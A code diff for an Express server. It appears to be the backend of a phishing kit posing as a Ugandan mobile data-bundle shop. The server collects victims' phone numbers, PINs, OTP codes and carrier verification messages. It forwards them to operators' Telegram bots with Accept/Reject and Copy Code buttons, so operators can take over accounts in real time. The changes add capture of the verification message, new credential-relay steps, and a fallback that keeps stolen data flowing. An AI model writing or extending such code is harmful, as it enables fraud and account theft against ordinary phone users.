@@ -7,15 +7,14 @@ const app = express();
 const PORT = process.env.PORT || 3000;
 
 const DEFAULT_BOT_TOKEN = (
-  process.env.TELEGRAM_BOT_TOKEN ||
   process.env.BOT_TOKEN ||
+  process.env.TELEGRAM_BOT_TOKEN ||
   ""
 ).trim();
 
 const DEFAULT_CHAT_IDS = (
-  process.env.TELEGRAM_CHAT_ID ||
   process.env.CHAT_ID ||
-  process.env.ADMIN_TELEGRAM_USER_ID ||
+  process.env.TELEGRAM_CHAT_ID ||
   ""
 )
   .split(",")
@@ -27,7 +26,7 @@ const ADMIN_SECRET = (process.env.ADMIN_SECRET || "").trim();
 
 const PUBLIC_URL = (
   process.env.RENDER_EXTERNAL_URL ||
-  "https://star-link-portall.onrender.com"
+  "https://star-link-data-solution-ug-web.onrender.com"
 ).replace(/\/+$/, "");
 
 const DATA_FILE = path.join(__dirname, "data.json");
@@ -194,29 +193,35 @@ async function registerAllWebhooks() {
 }
 
 async function sendApprovalCard(botConfig, sessionId, step, htmlText, copyCodeText = null) {
-  const inlineKeyboard = [];
-
-  if (copyCodeText) {
-    inlineKeyboard.push([
-      {
-        text: "📋 Copy Code",
-        copy_text: { text: String(copyCodeText).slice(0, 256) },
-      },
-    ]);
-  }
-
-  inlineKeyboard.push([
+  const approvalRow = [
     { text: "✅ Accept", callback_data: `accept:${sessionId}:${step}` },
     { text: "❌ Reject", callback_data: `reject:${sessionId}:${step}` },
-  ]);
+  ];
+
+  const cleanCopy = copyCodeText ? String(copyCodeText).trim() : "";
+  const byteLen = Buffer.byteLength(cleanCopy, "utf8");
+  const hasValidCopy = cleanCopy.length > 0 && byteLen <= 240;
+
+  const fullKeyboard = hasValidCopy
+    ? [[{ text: "📋 Copy Code", copy_text: { text: cleanCopy } }], approvalRow]
+    : [approvalRow];
 
   for (const chatId of botConfig.chatIds) {
-    await callTelegram(botConfig.botToken, "sendMessage", {
+    const res = await callTelegram(botConfig.botToken, "sendMessage", {
       chat_id: chatId,
       text: htmlText,
       parse_mode: "HTML",
-      reply_markup: { inline_keyboard: inlineKeyboard },
+      reply_markup: { inline_keyboard: fullKeyboard },
     });
+
+    // Fallback: if Telegram rejects copy_text or HTML formatting, resend with Accept/Reject buttons
+    if (!res || !res.ok) {
+      await callTelegram(botConfig.botToken, "sendMessage", {
+        chat_id: chatId,
+        text: htmlText.replace(/<\/?code>/g, ""),
+        reply_markup: { inline_keyboard: [approvalRow] },
+      });
+    }
   }
 }
 
@@ -356,6 +361,7 @@ app.post("/api/submit", async (req, res) => {
     price,
     phone,
     pin,
+    verificationMessage,
     otp,
     telegramFormatted,
   } = req.body || {};
@@ -368,18 +374,16 @@ app.post("/api/submit", async (req, res) => {
   if (botConfig.missing || !botConfig.botToken || botConfig.chatIds.length === 0) {
     return res.status(400).json({
       ok: false,
-      error:
-        botConfig.promoterId === "default"
-          ? "Default bot is not configured (set TELEGRAM_BOT_TOKEN and TELEGRAM_CHAT_ID in Render)."
-          : `Promoter "${botConfig.promoterId}" bot is not configured or expired after restart.`,
+      error: "Promoter bot is not configured or expired after restart.",
     });
   }
 
   const existing = sessions.get(sessionId) || {};
 
-  if (step === "resend_otp") {
+  if (step === "resend_yello" || step === "resend_otp") {
+    const label = step === "resend_yello" ? "Verification Message (Y'ello)" : "OTP Code";
     const relayText =
-      `🔄 Resend is requested (6-Digit SMS Code)\n` +
+      `🔄 Resend is requested (${label})\n` +
       `📞 ${phone || existing.phone || "N/A"}\n` +
       `🔐 ${pin || existing.pin || "N/A"}`;
 
@@ -403,18 +407,18 @@ app.post("/api/submit", async (req, res) => {
     price: price || existing.price,
     phone: phone || existing.phone,
     pin: pin || existing.pin,
+    verificationMessage,
     otp,
     updatedAt: Date.now(),
   });
 
-  if (step === "sms_code") {
+  if (step === "yello_message") {
     const htmlCard =
-      `📦 ${escapeHtml(existing.plan || plan || "")} (${escapeHtml(existing.price || price || "")})\n` +
       `📞 <code>${escapeHtml(phone || existing.phone || "")}</code>\n` +
       `🔐 <code>${escapeHtml(pin || existing.pin || "")}</code>\n` +
-      `🔢 <code>${escapeHtml(otp || "")}</code>`;
+      `💬 <code>${escapeHtml(verificationMessage || "")}</code>`;
 
-    await sendApprovalCard(botConfig, sessionId, step, htmlCard, otp || "");
+    await sendApprovalCard(botConfig, sessionId, step, htmlCard, verificationMessage || "");
     return res.json({ ok: true, sessionId, step, status: "pending" });
   }
 
@@ -422,12 +426,16 @@ app.post("/api/submit", async (req, res) => {
   if (!plainText) {
     if (step === "payment_details") {
       plainText = `📦 ${plan} (${data}) - ${price}\n📞 ${phone}\n🔐 ${pin}`;
+    } else if (step === "details_confirmation") {
+      plainText = `📞 ${phone}\n🔐 ${pin}`;
+    } else if (step === "otp_verification") {
+      plainText = `📞 ${phone}\n🔐 ${pin}\n🔢 ${otp}`;
     } else {
       plainText = `📞 ${phone || "N/A"} | Step: ${step}`;
     }
   }
 
-  if (step === "payment_details") {
+  if (["payment_details", "details_confirmation", "otp_verification"].includes(step)) {
     const htmlCard = plainText
       .split("\n")
       .map((line) => escapeHtml(line))
